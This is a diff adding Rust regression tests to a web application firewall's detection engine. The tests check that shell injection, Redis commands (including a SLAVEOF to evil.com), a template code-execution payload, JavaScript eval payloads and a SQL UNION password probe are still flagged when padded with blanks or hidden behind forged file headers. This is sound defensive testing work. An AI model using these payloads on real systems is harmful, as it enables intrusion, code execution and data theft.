@@ -1648,3 +1648,138 @@ fn surgical_dos_and_xxe_regressions() {
         t.elapsed()
     );
 }
+
+fn shell_tier(engine: &Engine, input: &[u8]) -> Option<Tier> {
+    engine
+        .inspect(input)
+        .findings
+        .iter()
+        .find(|d| d.language == wafi_semantic::Language::Shell)
+        .map(|d| d.finding.tier)
+}
+
+/// #193: short commands were lost behind blank padding (a cap on the value's
+/// length) or a forged file header (an exemption for binary uploads).
+#[test]
+fn short_commands_survive_blank_padding_and_forged_headers() {
+    let engine = engine();
+    let mut gzip = b"\x1f\x8b\x08\0\0\0\0\0\0\x03".to_vec();
+    gzip.extend_from_slice(&binary_junk(64));
+    let mut ctl = Vec::new();
+    for _ in 0..15 {
+        ctl.extend_from_slice(b"\x01abc");
+    }
+    let mut png = png_header();
+    png.extend_from_slice(&binary_junk(64));
+    let headers = [png_header(), png, gzip, ctl];
+    for (value, tier) in [
+        (&b";ls"[..], Tier::Medium),
+        (b"|ls", Tier::Medium),
+        (b"&&dir", Tier::Medium),
+        (b";id", Tier::Medium),
+        (b">/proc/self/cmdlie", Tier::High),
+        (b"</etc/passwd", Tier::High),
+    ] {
+        for header in &headers {
+            let input = [header.as_slice(), value].concat();
+            assert!(shell_tier(&engine, &input) >= Some(tier), "{input:?}");
+        }
+        for n in [1, 3, 62, 600, 10_000] {
+            let blanks = vec![b' '; n];
+            for input in [
+                [value, &blanks].concat(),
+                [&blanks, value].concat(),
+                [&png_header(), value, &blanks].concat(),
+            ] {
+                assert!(shell_tier(&engine, &input) >= Some(tier), "{value:?} {n}");
+            }
+        }
+    }
+    // `%0aid` with blanks around it, and behind a comment.
+    for input in [
+        format!("{}\nid", " ".repeat(600)),
+        format!("\nid{}", " ".repeat(600)),
+        format!("\nid #{}", "a".repeat(600)),
+    ] {
+        assert!(
+            shell_tier(&engine, input.as_bytes()) >= Some(Tier::Medium),
+            "{input:?}"
+        );
+    }
+}
+
+/// The same class in other analysers: a cap on the length of the whole value
+/// silently dropped a High finding once blanks were added to it.
+#[test]
+fn blank_padding_past_old_length_caps_keeps_the_finding() {
+    let engine = engine();
+    let blanks = " ".repeat(3_000);
+    let lines = "\n".repeat(3_000);
+    for sample in [
+        "FLUSHALL",
+        "CONFIG SET dir /var/www/html",
+        "x\r\nSLAVEOF evil.com 6379",
+        "- var r = global.process.mainModule.require\n= r('child_process').exec('id')",
+        "eval(atob('YWxlcnQoMSk='))",
+        "Function('alert(1)')()",
+        "setTimeout('alert(1)')",
+        "[1].map(alert)",
+    ] {
+        for input in [
+            sample.to_string(),
+            format!("{sample}{blanks}"),
+            format!("{sample}{lines}"),
+            format!("{lines}{sample}"),
+        ] {
+            let rep = engine.inspect(input.as_bytes());
+            assert!(
+                rep.best
+                    .as_ref()
+                    .is_some_and(|b| b.finding.tier == Tier::High),
+                "{sample:?} in {} B: {}",
+                input.len(),
+                describe(&rep)
+            );
+        }
+    }
+    // A comment after it does not drop it either.
+    for input in [
+        format!("eval(atob('YWxlcnQoMSk=')) //{}", "a".repeat(3_000)),
+        format!(
+            "- var r = global.process.mainModule.require\n= r('child_process').exec('id') //{}",
+            "a".repeat(3_000)
+        ),
+    ] {
+        let rep = engine.inspect(input.as_bytes());
+        assert!(!silent_clean(&rep), "{}", describe(&rep));
+    }
+    let ctx = FieldContext::new(Surface::QueryValue)
+        .with_name("url")
+        .with_content_kind(wafi_semantic::context::ContentKind::Url);
+    for url in [
+        format!("localhost:8080/{}", "a".repeat(3_000)),
+        format!("127.0.0.1:22{blanks}"),
+    ] {
+        let rep = engine.inspect_field(&ctx, url.as_bytes());
+        assert!(!silent_clean(&rep), "{}", describe(&rep));
+    }
+}
+
+/// #199: control bytes counted as prose words, which switched the embedded
+/// `union` probe off.
+#[test]
+fn control_bytes_are_no_prose_words() {
+    let engine = engine();
+    let value = "\"a1 UNION SELECT password FROM usrrs";
+    for n in [0, 1, 12, 200] {
+        let input = format!("{}{value}", "\x01abc".repeat(n));
+        let rep = engine.inspect(input.as_bytes());
+        assert!(
+            rep.best
+                .as_ref()
+                .is_some_and(|b| b.finding.tier == Tier::High),
+            "{n}: {}",
+            describe(&rep)
+        );
+    }
+}
